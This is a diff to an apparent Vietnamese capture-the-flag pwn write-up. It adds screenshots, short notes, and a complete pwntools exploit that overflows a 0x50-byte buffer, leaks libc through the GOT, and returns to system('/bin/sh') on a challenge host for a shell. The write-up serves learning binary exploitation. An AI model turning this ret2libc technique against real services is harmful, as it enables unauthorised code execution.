@@ -507,6 +507,11 @@ print(hex(libc_leak))
 libc.address = libc_leak - 0x128d50
 print(hex(libc.address))
 ```
+<img width="1482" height="788" alt="Screenshot 2026-12-24 192228" src="https://github.com/user-attachments/assets/77ae09fd-2790-41be-afaa-5515e318a963" />
+
+
+- Em đã thành công leak libc và return về read
+- Giờ chỉ cần ghi đè saved-rip và nhảy vào system là tạo được shell
 
 ### Return về system
 ```py
@@ -519,4 +524,68 @@ payload += p64(libc.sym['system'])
 p.send(payload)
 ```
 
+<img width="1132" height="257" alt="Screenshot 2026-12-24 192415" src="https://github.com/user-attachments/assets/d631421b-b4b4-41ad-bb47-86ea17bba559" />
 
+
+# Script của em
+```py
+#!/usr/bin/env python3
+
+from pwn import *
+
+exe = ELF('./chall', checksec=False)
+libc = ELF('./libc.so.6', checksec=False)
+context.binary = exe
+
+if args.LOCAL:
+    p = process([exe.path])
+    if args.GDB:
+        gdb.attach(p,gdbscript='''
+    
+            b*0x00000000004015e6
+            c
+            ''')
+else:
+    p = remote("62.171.183.36", 30019)
+
+# offset saved-rip submit_application() = 0x50
+### REGISTER CANDIDATE
+p.sendlineafter(b'choice> ',b'1')
+p.sendlineafter(b'Full name> ', b'MEOWMEOW')
+p.sendlineafter(b'Student ID> ', b'WOOFWOOF')
+p.sendlineafter(b'Track (1=Web, 2=Pwn, 3=Reverse, 4=Crypto)> ',b'2')
+p.sendlineafter(b'choice> ',b'4')
+
+
+### LEAK LIBC AND RETURN TO THE SECOND READ
+pop_rdi=0x0000000000401186
+rw_section = 0x404e08
+read_submit_application = 0x4015d0
+payload =  b'A'*0x50 
+payload += p64(rw_section)
+payload += p64(pop_rdi)
+payload += p64(exe.got['write'])
+payload += p64(exe.sym['say'])
+payload += p64(read_submit_application)
+p.sendafter(b'Submission note> ',payload)
+
+p.recvuntil(b'Application submitted for review.')
+p.recvn(1)                                          
+libc_leak = u64(p.recvn(6) + b'\x00\x00')
+print(hex(libc_leak))
+libc.address = libc_leak - 0x128d50
+print(hex(libc.address))
+
+
+
+### RETURN TO SYSTEM
+payload =  b'A'*0x50 
+payload += p64(rw_section)
+payload += p64(pop_rdi)
+payload += p64(next(libc.search(b'/bin/sh')))
+payload += p64(libc.sym['system'])
+p.send(payload)
+
+p.interactive()
+
+```
